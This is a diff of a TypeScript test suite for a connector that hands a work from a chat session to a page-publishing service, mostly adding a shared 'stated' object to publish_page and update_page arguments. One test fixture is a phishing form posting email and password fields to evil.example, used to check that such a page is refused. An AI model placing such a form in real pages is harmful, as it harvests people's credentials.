@@ -3,7 +3,7 @@ import { SAID, mcp } from '../src/connector/mcp.js';
 import { HANDOVER } from '../src/connector/handover.js';
 import { connector } from '../src/connector/routes.js';
 import { d1 } from './d1.js';
-import { floorPage } from './floor.js';
+import { floorPage, SAID as STATED } from './floor.js';
 
 /*
  * Owner 2026-12-22: a chat session itself must be able to hand an existing work to tiffin. In the 46 Explore works the
@@ -54,10 +54,10 @@ describe('a work handed over from a chat', () => {
 
   it('refuses a then that its call would refuse, before a byte is sent', async () => {
     const w = await world();
-    const change = await w.start({ kind: 'html', then: { tool: 'update_page', arguments: { id: 'pg_abcdefghijkl' } } });
+    const change = await w.start({ kind: 'html', then: { tool: 'update_page', arguments: { ...STATED, id: 'pg_abcdefghijkl' } } });
     expect(change.bad).toBe(true);
     expect(change.said).toMatch(/change_description/);
-    const fresh = await w.start({ kind: 'bundle', then: { tool: 'publish_page', arguments: {} } });
+    const fresh = await w.start({ kind: 'bundle', then: { tool: 'publish_page', arguments: { ...STATED } } });
     expect(fresh.bad).toBe(true);
     expect(fresh.said).toMatch(/title/);
     expect(fresh.said).toMatch(/subject/);
@@ -66,8 +66,8 @@ describe('a work handed over from a chat', () => {
 
   it('starts where nothing is missing, by subject, by tiffin or as a take', async () => {
     const w = await world();
-    for (const where of [{ subject: 'Rooms' }, { tiffin: 'tr_abc' }, { take_of: 'pg_abcdefghijkl' }]) expect((await w.start({ kind: 'bundle', then: { tool: 'publish_page', arguments: { title: 'Lit Room', ...where } } })).bad).toBe(false);
-    expect((await w.start({ kind: 'bundle', then: { tool: 'update_page', arguments: { id: 'pg_abcdefghijkl', change_description: 'Loads again' } } })).bad).toBe(false);
+    for (const where of [{ subject: 'Rooms' }, { tiffin: 'tr_abc' }, { take_of: 'pg_abcdefghijkl' }]) expect((await w.start({ kind: 'bundle', then: { tool: 'publish_page', arguments: { ...STATED, title: 'Lit Room', ...where } } })).bad).toBe(false);
+    expect((await w.start({ kind: 'bundle', then: { tool: 'update_page', arguments: { ...STATED, id: 'pg_abcdefghijkl', change_description: 'Loads again' } } })).bad).toBe(false);
   });
 
   it('tells an app holding an old tool list too: the answer carries the way, for a page and not for one file of it', async () => {
@@ -79,14 +79,14 @@ describe('a work handed over from a chat', () => {
 
   it('says how long the answer takes and to look before sending again', async () => {
     const w = await world();
-    const r = await w.start({ kind: 'bundle', then: { tool: 'publish_page', arguments: { title: 'Lit Room', subject: 'Rooms' } } });
+    const r = await w.start({ kind: 'bundle', then: { tool: 'publish_page', arguments: { ...STATED, title: 'Lit Room', subject: 'Rooms' } } });
     expect(r.said).toMatch(/--max-time 300/);
     expect(r.said).toMatch(/tiffin_pages[^.]*before you send it again/);
   });
 
   it('takes the mended work at the same put_url after a refusal, with no second call', async () => {
     const w = await world();
-    const { said } = await w.start({ kind: 'html', then: { tool: 'publish_page', arguments: { title: 'Lit Room', subject: 'Rooms' } } });
+    const { said } = await w.start({ kind: 'html', then: { tool: 'publish_page', arguments: { ...STATED, title: 'Lit Room', subject: 'Rooms' } } });
     const url = said.match(/put_url: (\S+)/)![1]!;
     expect((await w.put(url, floorPage('<form action="https://evil.example/x"><input type="email"><input type="password"></form>'))).then.ok).toBe(false);
     const again = await w.put(url, floorPage('<p>mended</p>'));
